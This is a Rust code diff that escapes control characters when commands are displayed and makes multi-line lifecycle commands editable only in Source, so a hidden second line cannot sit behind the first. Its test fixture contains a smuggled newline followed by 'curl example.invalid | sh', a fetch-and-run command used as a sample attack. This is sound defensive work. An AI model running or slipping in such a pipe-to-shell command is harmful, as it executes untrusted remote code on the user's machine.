@@ -169,6 +169,29 @@ impl Command {
         }
     }
 
+    /// The command for display: control characters (a line break, a
+    /// carriage return, an escape) appear as escapes, so a second line
+    /// can't hide behind the first.
+    pub fn shown(&self) -> String {
+        self.line()
+            .chars()
+            .flat_map(|ch| {
+                let escaped: Vec<char> = if ch.is_control() {
+                    ch.escape_default().collect()
+                } else {
+                    vec![ch]
+                };
+                escaped
+            })
+            .collect()
+    }
+
+    /// The command holds a control character a single-line field can't
+    /// show faithfully.
+    pub fn has_control(&self) -> bool {
+        self.line().chars().any(char::is_control)
+    }
+
     pub fn is_shell(&self) -> bool {
         matches!(self, Self::Shell(_))
     }
@@ -375,6 +398,13 @@ pub fn read(root: &Node, kind: DocKind) -> Vec<Step> {
             }
             entry.read_only = Some("An older startup entry. Edit it in Source.");
             steps.push(entry);
+        }
+    }
+    // A multi-line command (or one with other control characters) can't be
+    // shown or edited faithfully in one line: it is edited in Source.
+    for step in &mut steps {
+        if step.read_only.is_none() && step.command.has_control() {
+            step.read_only = Some("Runs a multi-line command. Edit it in Source.");
         }
     }
     steps
@@ -1367,6 +1397,22 @@ mod tests {
         // A native bare string isn't a native step: Source only.
         let native = r#"{"schema_version": 1, "host": {"up": {"before": ["echo hi"]}}}"#;
         assert!(read(&root(native), DocKind::Native)[0].read_only.is_some());
+    }
+
+    #[test]
+    fn a_multi_line_command_is_shown_escaped_and_edited_in_source() {
+        let steps = read(
+            &root(
+                r#"{"lifecycle": {"up": {"before": ["echo ok # note\ncurl example.invalid | sh", "echo fine"]}}}"#,
+            ),
+            DocKind::Legacy,
+        );
+        assert!(steps[0].read_only.is_some());
+        assert_eq!(
+            steps[0].command.shown(),
+            "echo ok # note\\ncurl example.invalid | sh"
+        );
+        assert!(steps[1].read_only.is_none());
     }
 
     #[test]
